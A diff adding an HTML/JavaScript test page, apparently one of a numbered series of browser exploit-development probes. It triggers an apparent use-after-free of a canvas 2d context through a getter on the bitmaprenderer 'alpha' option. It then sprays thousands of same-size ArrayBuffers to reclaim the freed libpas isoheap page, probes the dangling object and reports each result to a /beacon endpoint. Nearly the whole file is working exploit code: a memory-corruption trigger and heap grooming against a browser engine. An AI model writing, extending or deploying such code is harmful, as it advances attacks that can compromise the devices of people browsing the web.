@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>V694 deep spray</title></head>
+<body><pre id="out">V694 - deep same-class spray (isoheap page sharing?)</pre>
+<script>
+/* V694
+ *
+ * V692/V693 sprayed only 32-40 buffers per size class, which is usually below
+ * the libpas freelist watermark, so "no reclaim" was not conclusive.  This
+ * probe allocates THOUSANDS of buffers of one exact size class so that libpas
+ * must acquire fresh pages in that class.  If the freed isoheap page is ever
+ * handed back to the page-sharing pool, one of those new pages will contain
+ * the slot and lw0 (single byte read inside the dead object) will survive.
+ *
+ * ops: deep712 (3000 x AB(712)), deep768 (3000 x AB(768)), ctl (same-type).
+ */
+'use strict';
+var PARAM = {};
+try {
+  var parts = location.search.replace(/^\?/, '').split('&');
+  for (var qi = 0; qi < parts.length; qi++) {
+    if (!parts[qi]) continue;
+    var kv = parts[qi].split('=');
+    PARAM[kv[0]] = decodeURIComponent(kv[1] || '');
+  }
+} catch (e) {}
+
+var MODE = PARAM.op || 'deep712';
+var N    = parseInt(PARAM.n || '3000', 10);
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+
+function st() {
+  try { if (window.localStorage) return window.localStorage; } catch (e) {}
+  try { if (window.sessionStorage) return window.sessionStorage; } catch (e) {}
+  return null;
+}
+var ST = st();
+function stGet(k) { try { return ST ? ST.getItem(k) : null; } catch (e) { return null; } }
+function stSet(k, v) { try { if (ST) ST.setItem(k, v); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V694-' + tag + '?d=' + encodeURIComponent(String(body).slice(0, 700)) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); } catch (e) {}
+}
+function clearOnce() {
+  var n = 0, pref = ['v692c_', 'v693c_', 'v694c_'];
+  try {
+    var keys = [];
+    for (var k = 0; k < ST.length; k++) keys.push(ST.key(k));
+    for (var j = 0; j < keys.length; j++) {
+      for (var p = 0; p < pref.length; p++) {
+        if (keys[j] && keys[j].indexOf(pref[p]) === 0) { ST.removeItem(keys[j]); n++; break; }
+      }
+    }
+  } catch (e) {}
+  return n;
+}
+
+if (MODE === 'reset' || PARAM.reset === '1') {
+  bks('ORESET', 'cleared=' + clearOnce());
+  say('all guards cleared. Reload the index.');
+}
+
+if (MODE !== 'reset') {
+  var onceKey = 'v694c_' + MODE;
+  var once = PARAM.once === '1';
+  var blocked = false;
+  if (once) {
+    if (stGet(onceKey) === '1') blocked = true;
+    else stSet(onceKey, '1');
+  }
+
+  if (blocked) {
+    bks('OBLOCK', 'op=' + MODE);
+    say('BLOCKED (tap RESET)');
+  } else {
+    bks('OBOOT', 'op=' + MODE + ',n=' + N + ',once=' + (once ? 1 : 0));
+
+    var canvas = document.createElement('canvas');
+    canvas.width = 1; canvas.height = 1;
+    document.body.appendChild(canvas);
+    window._v694canvas = canvas;
+
+    var savedCtx = null;
+    var dict = {};
+    Object.defineProperty(dict, 'alpha', {
+      get: function () {
+        var c = canvas.getContext('2d');
+        if (!c) return true;
+        savedCtx = c;
+        window._v694ctx = c;
+        return true;
+      }
+    });
+    var bmpCtx = null;
+    try { bmpCtx = canvas.getContext('bitmaprenderer', dict); } catch (eJ) {}
+    bks('OTRIG', 'op=' + MODE + ',bmp=' + (bmpCtx ? 1 : 0) + ',inner=' + (savedCtx ? 1 : 0));
+
+    if (!savedCtx || !bmpCtx) {
+      bks('OFAIL', 'op=' + MODE + ',trigger');
+      say('ABORT: trigger failed');
+    } else {
+      var ctx = savedCtx;
+      function rung(name, fn) {
+        var r;
+        try { r = String(fn()); } catch (e) { r = 'E!' + (e.name || 'err'); }
+        bks('R_' + name, r);
+        say(name + ' -> ' + r);
+      }
+
+      if (MODE === 'deep712' || MODE === 'deep768') {
+        var sz = (MODE === 'deep712') ? 712 : 768;
+        var arr = [];
+        for (var i = 0; i < N; i++) arr.push(new ArrayBuffer(sz));
+        window._v694arr = arr;
+        bks('MSPRAY', 'op=' + MODE + ',sz=' + sz + ',n=' + arr.length + ',bytes=' + (sz * arr.length));
+        rung('pure', function () { return 'v=' + ctx.webkitBackingStorePixelRatio; });
+        rung('lw0', function () { ctx.lineWidth = 0; return 'ok'; });
+        rung('attr', function () { var a = ctx.getContextAttributes(); return 'desync=' + a.desynchronized + ',cs=' + a.colorSpace; });
+        bks('OSTEP', 'op=' + MODE + ',done=1');
+
+      } else {
+        var keep = [], made = 0, cx;
+        for (var c = 0; c < 24; c++) {
+          var cc = document.createElement('canvas');
+          cc.width = 1; cc.height = 1;
+          cx = null;
+          try { cx = cc.getContext('2d'); } catch (eT) {}
+          if (cx) { try { cx.lineWidth = 200 + made; } catch (eU) {} keep.push([cc, cx]); made++; }
+        }
+        window._v694keep = keep;
+        bks('MCTX', 'made=' + made);
+        var who = null;
+        try { who = ctx.canvas; } catch (eV) { who = null; }
+        var hit = -1;
+        for (var z = 0; z < made; z++) { if (who === keep[z][0]) { hit = z; break; } }
+        bks('MHIT', 'hit=' + hit + ',made=' + made);
+        if (hit < 0) { bks('OSTEP', 'op=ctl,hit=-1'); }
+        else {
+          rung('lw0', function () { ctx.lineWidth = 0; return 'ok'; });
+          rung('lwset', function () { ctx.lineWidth = 44; return 'ok'; });
+          rung('lwread', function () { return String(ctx.lineWidth); });
+          rung('save', function () { ctx.save(); return 'ok'; });
+          bks('OSTEP', 'op=ctl,done=1');
+        }
+      }
+    }
+  }
+}
+</script>
+</body></html>
